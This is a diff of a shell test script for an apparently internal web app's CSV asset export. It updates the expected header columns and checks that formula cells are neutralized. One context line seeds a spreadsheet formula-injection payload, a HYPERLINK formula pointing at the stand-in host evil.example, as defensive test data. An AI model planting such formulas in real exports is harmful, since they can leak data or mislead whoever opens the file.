@@ -123,7 +123,7 @@ select '$SID', $TURN, 'step', 'Injection test', '=HYPERLINK("http://evil.example
 SQL
 CSV=$(sp $S -H "Cookie: kc_session=$(cat sp_interviewer.jar)" $U/api/export/assets)
 t "csv has header and the asset"    "$(echo "$CSV" | grep -c 'Elm St Lift Station')" 1
-t "csv header columns"              "$(echo "$CSV" | head -1 | tr -d '\357\273\277\r')" '"asset","task","type","note","employee","interviewed_on","confidence","procedure_status"'
+t "csv header columns"              "$(echo "$CSV" | head -1 | tr -d '\357\273\277\r')" '"registry_tag","registry_name","said_as","task","type","note","employee","interviewed_on","confidence","procedure_status"'
 t "formula in a cell is neutralized" "$(echo "$CSV" | grep -c "\"'=HYPERLINK")" 1
 t "no cell starts with a bare ="     "$(echo "$CSV" | grep -c '^"=')" 0
 t "csv content type"                "$(curl -s -o /dev/null -w '%{content_type}' -H "Host: $S" -H "Cookie: kc_session=$(cat sp_interviewer.jar)" $U/api/export/assets)" "text/csv; charset=utf-8"
